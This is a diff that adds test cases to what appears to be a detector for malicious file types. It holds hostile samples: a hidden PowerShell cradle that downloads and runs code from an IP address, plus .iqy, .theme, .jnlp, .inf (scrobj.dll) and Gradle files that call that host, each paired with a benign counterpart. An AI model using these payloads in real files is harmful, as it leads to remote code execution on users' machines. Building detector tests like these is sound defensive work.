@@ -38,6 +38,34 @@ FINE = {
 }
 
 
+F = "power~~shell -w hid~~den -c I~~EX(New-Object Net.Web~~Client).Down~~loadString('http://45.83.12.9/a')"
+REST = {
+ 'iqy': ('a.iqy', 'WEB\n1\nhttp://45.83.12.9/q.dat\n\nSelection=AllTables\n'),
+ 'theme': ('a.theme', '[Theme]\nDisplayName=A\n[Control Panel\\Desktop]\nWallpaper=\\\\45.83.12.9\\s\\a.jpg\n[VisualStyles]\nPath=\\\\45.83.12.9\\s\\a.msstyles\n'),
+ 'theme saver': ('a.theme', '[Theme]\nDisplayName=A\n[boot]\nSCRNSAVE.EXE=\\\\45.83.12.9\\s\\a.scr\n'),
+ 'jnlp': ('a.jnlp', X + '<jnlp spec="1.0+" codebase="http://45.83.12.9/" href="a.jnlp"><information><title>Doc</title></information><security><all-permissions/></security><resources><jar href="a.jar"/></resources><application-desc main-class="A"/></jnlp>'),
+ 'inf': ('a.inf', '[version]\nSignature=$chicago$\n[DefaultInstall_SingleUser]\nUnRegisterOCXs=U\n[U]\n%11%\\scr~~obj.dll,NI,http://45.83.12.9/a.sct\n'),
+ 'application': ('a.application', X + '<asmv1:assembly xmlns:asmv1="urn:schemas-microsoft-com:asm.v1"><deployment install="true"/><deploymentProvider codebase="http://45.83.12.9/a.application"/></asmv1:assembly>'),
+ 'gradle': ('build.gradle', "task a { doFirst { ['cmd','/c',\"" + F.replace('"', "'") + "\"].ex~~ecute() } }\n"),
+ 'gradle exec': ('build.gradle', "task a(type: Exec) { commandLine 'cmd', '/c', '" + F.replace("'", '"') + "' }\n"),
+}
+REST_FINE = {
+ 'iqy': ('a.iqy', 'WEB\n1\nhttps://www.example.com/rates.html\n\nSelection=AllTables\n'),
+ 'theme': ('a.theme', '[Theme]\nDisplayName=A\n[Control Panel\\Desktop]\nWallpaper=%SystemRoot%\\web\\wallpaper\\a.jpg\n[boot]\nSCRNSAVE.EXE=%SystemRoot%\\system32\\scrnsave.scr\n'),
+ 'jnlp': ('a.jnlp', X + '<jnlp spec="1.0+" codebase="https://apps.example.com/" href="a.jnlp"><information><title>Doc</title></information><security><all-permissions/></security><resources><jar href="a.jar"/></resources><application-desc main-class="A"/></jnlp>'),
+ 'inf': ('a.inf', '[Version]\nSignature="$Windows NT$"\nClass=USB\nProvider=%P%\n[Manufacturer]\n%P%=D,NTamd64\n[D.NTamd64]\n"Device"=I,USB\\VID_1234\n[I.NT]\nCopyFiles=F\n'),
+ 'pth': ('a.pth', "import os; var = 'SETUPTOOLS_USE_DISTUTILS'; enabled = os.environ.get(var, 'local') == 'local'; enabled and __import__('_distutils_hack').add_shim();\n"),
+ 'csproj': ('a.csproj', '<Project Sdk="Microsoft.NET.Sdk"><Target Name="P" AfterTargets="Build"><Ex~~ec Command="xcopy /y $(TargetPath) $(SolutionDir)out"/></Target></Project>'),
+ 'ipynb': ('a.ipynb', '{"cells":[{"cell_type":"code","source":["!pip install pandas\\n","import pandas as pd"],"outputs":[],"metadata":{}}],"nbformat":4,"nbformat_minor":5,"metadata":{}}'),
+ 'makefile': ('Makefile', 'all:\n\tgcc -O2 a.c -o a\nclean:\n\trm -f a\n'),
+ 'ahk': ('a.ahk', '#Persistent\n^!n::Run, notepad.exe\nreturn\n'),
+ 'gradle': ('build.gradle', "def rev = 'git rev-parse HEAD'.execute().text\ntask a(type: Exec) { commandLine 'cmd', '/c', 'npm run build' }\n"),
+ 'theme at home': ('a.theme', '[Theme]\n[Control Panel\\Desktop]\nWallpaper=\\\\nas\\pictures\\a.jpg\n'),
+ 'console of a server': ('a.jnlp', X + '<jnlp spec="1.0+" codebase="http://192.168.1.20/"><application-desc main-class="A"/></jnlp>'),
+ 'setup file that registers': ('a.inf', '[version]\nSignature=$chicago$\n[DefaultInstall]\nRegisterOCXs=R\n[R]\n%11%\\msxml3.dll\n'),
+}
+
+
 def rate(name, text):
     r = E.new_result('')
     E.analyze_blob(r, name, P(text).encode(), E.new_ctx(), 0)
@@ -62,8 +90,16 @@ class OddFiles(unittest.TestCase):
                 score, why = rate(*x)
                 self.assertLess(score, 20, why)
 
+    def test_the_rest(self):
+        for k, x in REST.items():
+            with self.subTest(k):
+                self.assertGreaterEqual(rate(*x)[0], 45)
+        for k, x in REST_FINE.items():
+            with self.subTest(k):
+                self.assertLess(rate(*x)[0], 25, k)
+
     def test_large_files_do_not_take_long(self):
-        for ext, part in (('library-ms', '<url>\\\\a.b\\c</url> xmlns="'), ('contact', '<value>a.exe '), ('vsto', 'http://45.'), ('xml', '/windows/2004/02/mit/task <logontrigger <command>')):
+        for ext, part in (('library-ms', '<url>\\\\a.b\\c</url> xmlns="'), ('contact', '<value>a.exe '), ('vsto', 'http://45.'), ('gradle', "['a', "), ('gradle', "'a'.execute("), ('gradle', 'commandline "'), ('theme', 'path=file:'), ('inf', 'scr' 'obj.dll,'), ('iqy', 'http://'), ('xml', '/windows/2004/02/mit/task <logontrigger <command>')):
             with self.subTest(ext):
                 start = time.perf_counter()
                 O.signs(ext, part * (2_000_000 // len(part)))
